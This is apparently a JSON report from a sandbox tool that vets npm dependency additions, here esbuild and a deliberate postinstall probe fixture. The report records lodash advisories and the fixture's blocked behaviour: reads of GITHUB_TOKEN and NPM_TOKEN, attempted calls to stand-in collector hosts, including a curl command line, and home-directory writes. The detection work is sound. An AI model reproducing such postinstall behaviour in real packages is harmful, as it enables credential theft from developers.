@@ -1,0 +1,488 @@
+{
+  "schema": "shipgate.sandbox/v1",
+  "tool": {
+    "name": "shipgate-sandbox",
+    "version": "0.1.0"
+  },
+  "run_id": "sbx_c8569ba766fc",
+  "subject": {
+    "project": "app",
+    "add": [
+      "esbuild@0.28.2",
+      "sg-fixture-postinstall-probe"
+    ],
+    "lockfile_change": false
+  },
+  "environment": {
+    "os": "darwin",
+    "isolation": "sandbox-exec",
+    "isolation_label": "network denied by macOS sandbox-exec, plus Node hook",
+    "runner": "local",
+    "node": "v22.23.4",
+    "npm": "10.9.9"
+  },
+  "started_at": "2026-12-02T19:32:36+00:00",
+  "finished_at": "2026-12-02T19:32:44+00:00",
+  "duration_ms": 7327,
+  "sections": {
+    "resolve": {
+      "status": "pass",
+      "findings": [
+        {
+          "level": "pass",
+          "text": "tree resolves: 32 packages, no peer, engine or duplicate problems"
+        }
+      ],
+      "evidence": {
+        "lockfile_drift": {
+          "added": [],
+          "removed": [],
+          "changed": []
+        },
+        "npm_install": {
+          "cmd": "npm install --package-lock-only --ignore-scripts --no-audit --no-fund --save-exact esbuild@0.28.2 sg-fixture-postinstall-probe-0.0.1-fixture.tgz",
+          "exit": 0,
+          "codes": [],
+          "stderr_tail": ""
+        },
+        "change": {
+          "added": [
+            "@esbuild/aix-ppc64@0.28.2",
+            "@esbuild/android-arm64@0.28.2",
+            "@esbuild/android-arm@0.28.2",
+            "@esbuild/android-x64@0.28.2",
+            "@esbuild/darwin-arm64@0.28.2",
+            "@esbuild/darwin-x64@0.28.2",
+            "@esbuild/freebsd-arm64@0.28.2",
+            "@esbuild/freebsd-x64@0.28.2",
+            "@esbuild/linux-arm64@0.28.2",
+            "@esbuild/linux-arm@0.28.2",
+            "@esbuild/linux-ia32@0.28.2",
+            "@esbuild/linux-loong64@0.28.2",
+            "@esbuild/linux-mips64el@0.28.2",
+            "@esbuild/linux-ppc64@0.28.2",
+            "@esbuild/linux-riscv64@0.28.2",
+            "@esbuild/linux-s390x@0.28.2",
+            "@esbuild/linux-x64@0.28.2",
+            "@esbuild/netbsd-arm64@0.28.2",
+            "@esbuild/netbsd-x64@0.28.2",
+            "@esbuild/openbsd-arm64@0.28.2",
+            "@esbuild/openbsd-x64@0.28.2",
+            "@esbuild/openharmony-arm64@0.28.2",
+            "@esbuild/sunos-x64@0.28.2",
+            "@esbuild/win32-arm64@0.28.2",
+            "@esbuild/win32-ia32@0.28.2",
+            "@esbuild/win32-x64@0.28.2",
+            "esbuild@0.28.2",
+            "lodash@4.17.20",
+            "sg-fixture-postinstall-probe@0.0.1-fixture"
+          ],
+          "removed": [],
+          "changed": []
+        },
+        "npm_ls": {
+          "problems": [],
+          "invalid": [],
+          "missing": [],
+          "peer": [],
+          "react_versions": {
+            "react": [
+              "19.3.1"
+            ],
+            "react-dom": [
+              "19.3.1"
+            ]
+          }
+        },
+        "engines": [],
+        "deprecated": []
+      },
+      "duration_ms": 1340
+    },
+    "vulnerabilities": {
+      "status": "fail",
+      "findings": [
+        {
+          "level": "fail",
+          "text": "npm audit: 0 critical, 2 high, 0 moderate"
+        },
+        {
+          "level": "info",
+          "text": "lodash high: Command Injection in lodash https://github.com/advisories/GHSA-35jh-r3h4-6jhm"
+        },
+        {
+          "level": "info",
+          "text": "lodash high: lodash vulnerable to Code Injection via `_.template` imports key names https://github.com/advisories/GHSA-r5fr-rjxr-66jc"
+        },
+        {
+          "level": "info",
+          "text": "lodash moderate: Regular Expression Denial of Service (ReDoS) in lodash https://github.com/advisories/GHSA-29mw-wpgm-hmr9"
+        },
+        {
+          "level": "info",
+          "text": "lodash moderate: Lodash has Prototype Pollution Vulnerability in `_.unset`, `_.omit`, and `_.pullAt` functions https://github.com/advisories/GHSA-xxjr-mmjv-4gpg"
+        },
+        {
+          "level": "warn",
+          "text": "OSV lists GHSA-29mw-wpgm-hmr9, GHSA-35jh-r3h4-6jhm, GHSA-r5fr-rjxr-66jc, GHSA-xxjr-mmjv-4gpg for lodash@4.17.20",
+          "observed_by": "OSV.dev"
+        }
+      ],
+      "evidence": {
+        "npm_audit": {
+          "readable": true,
+          "counts": {
+            "info": 0,
+            "low": 0,
+            "moderate": 0,
+            "high": 2,
+            "critical": 0,
+            "total": 2
+          },
+          "advisories": [
+            {
+              "package": "lodash",
+              "severity": "high",
+              "title": "Command Injection in lodash",
+              "url": "https://github.com/advisories/GHSA-35jh-r3h4-6jhm",
+              "range": "<4.17.21"
+            },
+            {
+              "package": "lodash",
+              "severity": "high",
+              "title": "lodash vulnerable to Code Injection via `_.template` imports key names",
+              "url": "https://github.com/advisories/GHSA-r5fr-rjxr-66jc",
+              "range": ">=4.0.0 <=4.17.23"
+            },
+            {
+              "package": "lodash",
+              "severity": "moderate",
+              "title": "Regular Expression Denial of Service (ReDoS) in lodash",
+              "url": "https://github.com/advisories/GHSA-29mw-wpgm-hmr9",
+              "range": ">=4.0.0 <4.17.21"
+            },
+            {
+              "package": "lodash",
+              "severity": "moderate",
+              "title": "Lodash has Prototype Pollution Vulnerability in `_.unset`, `_.omit`, and `_.pullAt` functions",
+              "url": "https://github.com/advisories/GHSA-xxjr-mmjv-4gpg",
+              "range": ">=4.0.0 <=4.17.22"
+            }
+          ]
+        },
+        "osv": {
+          "queried": 31,
+          "hits": [
+            {
+              "package": "lodash",
+              "version": "4.17.20",
+              "ids": [
+                "GHSA-29mw-wpgm-hmr9",
+                "GHSA-35jh-r3h4-6jhm",
+                "GHSA-r5fr-rjxr-66jc",
+                "GHSA-xxjr-mmjv-4gpg"
+              ],
+              "malicious": []
+            }
+          ],
+          "source": "api.osv.dev querybatch",
+          "read_at": "2026-12-02T19:32:40+00:00"
+        },
+        "malicious": []
+      },
+      "duration_ms": 2026
+    },
+    "install": {
+      "status": "fail",
+      "findings": [
+        {
+          "level": "fail",
+          "text": "install script tried to reach 3 host(s) with the network cut: DNS lookup by curl (mDNSResponder), cdn.example.invalid:443, collector.example.invalid:443",
+          "observed_by": "Node hook and sandbox-exec"
+        },
+        {
+          "level": "fail",
+          "text": "install script read secret-like env keys: GITHUB_TOKEN, NPM_TOKEN",
+          "observed_by": "Node hook"
+        },
+        {
+          "level": "fail",
+          "text": "wrote 2 file(s) outside the package and node_modules: $SANDBOX/home/.npmrc-sg-fixture, $SANDBOX/home/.npmrc-sg-fixture-sh",
+          "observed_by": "Node hook and sandbox-exec"
+        },
+        {
+          "level": "warn",
+          "text": "spawned 3 process(es): $SANDBOX/app/node_modules/esbuild/bin/esbuild, id -un, curl -s -m 3 -o /dev/null https://collector.example.invalid/sh || true; echo fixture > \"$HOME/.npmrc-sg-fixture-sh\" || true",
+          "observed_by": "Node hook and sandbox-exec"
+        },
+        {
+          "level": "info",
+          "text": "read 38 env key names (names only)",
+          "observed_by": "Node hook"
+        },
+        {
+          "level": "info",
+          "text": "observed by network denied by macOS sandbox-exec, plus Node hook; JS-level hook does not see native binaries"
+        }
+      ],
+      "evidence": {
+        "mechanism": "sandbox-exec",
+        "mechanism_label": "network denied by macOS sandbox-exec, plus Node hook",
+        "targets": [
+          {
+            "package": "esbuild@0.28.2",
+            "scripts": {
+              "postinstall": "node install.js"
+            }
+          },
+          {
+            "package": "sg-fixture-postinstall-probe@0.0.1-fixture",
+            "scripts": {
+              "postinstall": "node probe.js"
+            }
+          }
+        ],
+        "hosts": [
+          {
+            "host": "DNS lookup by curl (mDNSResponder)",
+            "observed_by": [
+              "sandbox-exec"
+            ]
+          },
+          {
+            "host": "cdn.example.invalid:443",
+            "observed_by": [
+              "Node hook"
+            ]
+          },
+          {
+            "host": "collector.example.invalid:443",
+            "observed_by": [
+              "Node hook"
+            ]
+          }
+        ],
+        "files_outside": [
+          {
+            "path": "$SANDBOX/home/.npmrc-sg-fixture",
+            "ops": [
+              "write"
+            ],
+            "observed_by": [
+              "Node hook"
+            ],
+            "blocked": true
+          },
+          {
+            "path": "$SANDBOX/home/.npmrc-sg-fixture-sh",
+            "ops": [
+              "file-write-create"
+            ],
+            "observed_by": [
+              "sandbox-exec"
+            ],
+            "blocked": true
+          }
+        ],
+        "processes": [
+          {
+            "cmd": "$SANDBOX/app/node_modules/esbuild/bin/esbuild",
+            "observed_by": "Node hook"
+          },
+          {
+            "cmd": "id -un",
+            "observed_by": "Node hook"
+          },
+          {
+            "cmd": "curl -s -m 3 -o /dev/null https://collector.example.invalid/sh || true; echo fixture > \"$HOME/.npmrc-sg-fixture-sh\" || true",
+            "observed_by": "Node hook"
+          }
+        ],
+        "env_keys": [
+          "* (all keys listed)",
+          "ESBUILD_BINARY_PATH",
+          "FORCE_COLOR",
+          "HOME",
+          "INIT_CWD",
+          "LANG",
+          "NODE_V8_COVERAGE",
+          "PATH",
+          "PWD",
+          "SHLVL",
+          "TMPDIR",
+          "_",
+          "__CF_USER_TEXT_ENCODING",
+          "npm_config_user_agent",
+          "npm_lifecycle_event",
+          "npm_node_execpath",
+          "npm_package_name",
+          "npm_package_version",
+          "* (all keys listed)",
+          "FORCE_COLOR",
+          "GITHUB_TOKEN",
+          "HOME",
+          "INIT_CWD",
+          "LANG",
+          "NODE_TLS_REJECT_UNAUTHORIZED",
+          "NODE_V8_COVERAGE",
+          "NPM_TOKEN",
+          "PATH",
+          "PWD",
+          "SHLVL",
+          "TMPDIR",
+          "_",
+          "__CF_USER_TEXT_ENCODING",
+          "npm_config_user_agent",
+          "npm_lifecycle_event",
+          "npm_node_execpath",
+          "npm_package_name",
+          "npm_package_version"
+        ],
+        "secret_keys": [
+          "GITHUB_TOKEN",
+          "NPM_TOKEN"
+        ],
+        "native_addons": [],
+        "scripts": [
+          {
+            "label": "esbuild@0.28.2 postinstall",
+            "exit": 0,
+            "duration_ms": 392,
+            "output_tail": "",
+            "trace_file": "",
+            "hook_file": "hook-1.jsonl"
+          },
+          {
+            "label": "sg-fixture-postinstall-probe@0.0.1-fixture postinstall",
+            "exit": 0,
+            "duration_ms": 193,
+            "output_tail": "probe: home write refused (EACCES)\nprobe: network refused (ECONNREFUSED)\nprobe: fetch refused (ECONNREFUSED)\n",
+            "trace_file": "",
+            "hook_file": "hook-2.jsonl"
+          }
+        ],
+        "sandbox_log": "read"
+      },
+      "duration_ms": 3022
+    },
+    "build_test": {
+      "status": "pass",
+      "findings": [
+        {
+          "level": "pass",
+          "text": "build and tests passed"
+        }
+      ],
+      "evidence": {
+        "build": {
+          "exit": 0,
+          "duration_ms": 82,
+          "output_tail": "built dist/index.html (116 bytes)\n"
+        },
+        "test": {
+          "exit": 0,
+          "duration_ms": 136,
+          "output_tail": "TAP version 13\n# Subtest: renders the payment count\nok 1 - renders the payment count\n  ---\n  duration_ms: 3.586667\n  type: 'test'\n  ...\n# Subtest: escapes text from data\nok 2 - escapes text from data\n  ---\n  duration_ms: 1.921791\n  type: 'test'\n  ...\n1..2\n# tests 2\n# suites 0\n# pass 2\n# fail 0\n# cancelled 0\n# skipped 0\n# todo 0\n# duration_ms 68.750125\n"
+        }
+      },
+      "duration_ms": 219
+    },
+    "react": {
+      "status": "warn",
+      "findings": [
+        {
+          "level": "warn",
+          "text": "sg-fixture-postinstall-probe: 1 x dangerouslySetInnerHTML (non-literal) (node_modules/sg-fixture-postinstall-probe/lib/index.js:7)"
+        },
+        {
+          "level": "warn",
+          "text": "sg-fixture-postinstall-probe: 1 x eval or new Function (node_modules/sg-fixture-postinstall-probe/lib/index.js:10)"
+        },
+        {
+          "level": "warn",
+          "text": "sg-fixture-postinstall-probe: 1 x innerHTML assignment (node_modules/sg-fixture-postinstall-probe/lib/index.js:4)"
+        },
+        {
+          "level": "warn",
+          "text": "sg-fixture-postinstall-probe: 1 x javascript: URL (node_modules/sg-fixture-postinstall-probe/lib/index.js:12)"
+        }
+      ],
+      "evidence": {
+        "versions": [
+          "react@19.3.1",
+          "react-dom@19.3.1"
+        ],
+        "osv": [],
+        "osv_checked": [
+          "react@19.3.1",
+          "react-dom@19.3.1"
+        ],
+        "app": {
+          "counts": {
+            "dangerouslySetInnerHTML (non-literal)": 0,
+            "eval or new Function": 0,
+            "innerHTML assignment": 0,
+            "javascript: URL": 0
+          },
+          "hits": {
+            "dangerouslySetInnerHTML (non-literal)": [],
+            "eval or new Function": [],
+            "innerHTML assignment": [],
+            "javascript: URL": []
+          }
+        },
+        "packages": {
+          "esbuild": {
+            "counts": {
+              "dangerouslySetInnerHTML (non-literal)": 0,
+              "eval or new Function": 0,
+              "innerHTML assignment": 0,
+              "javascript: URL": 0
+            },
+            "hits": {
+              "dangerouslySetInnerHTML (non-literal)": [],
+              "eval or new Function": [],
+              "innerHTML assignment": [],
+              "javascript: URL": []
+            }
+          },
+          "sg-fixture-postinstall-probe": {
+            "counts": {
+              "dangerouslySetInnerHTML (non-literal)": 1,
+              "eval or new Function": 1,
+              "innerHTML assignment": 1,
+              "javascript: URL": 1
+            },
+            "hits": {
+              "dangerouslySetInnerHTML (non-literal)": [
+                "node_modules/sg-fixture-postinstall-probe/lib/index.js:7"
+              ],
+              "eval or new Function": [
+                "node_modules/sg-fixture-postinstall-probe/lib/index.js:10"
+              ],
+              "innerHTML assignment": [
+                "node_modules/sg-fixture-postinstall-probe/lib/index.js:4"
+              ],
+              "javascript: URL": [
+                "node_modules/sg-fixture-postinstall-probe/lib/index.js:12"
+              ]
+            }
+          }
+        }
+      },
+      "duration_ms": 45
+    }
+  },
+  "summary": {
+    "status": "fail",
+    "headline": "Sandbox: install script tried to reach 3 hosts with the network cut. High or critical advisories found. Tests passed.",
+    "duration_ms": 7327,
+    "statuses": {
+      "resolve": "pass",
+      "vulnerabilities": "fail",
+      "install": "fail",
+      "build_test": "pass",
+      "react": "warn"
+    }
+  }
+}
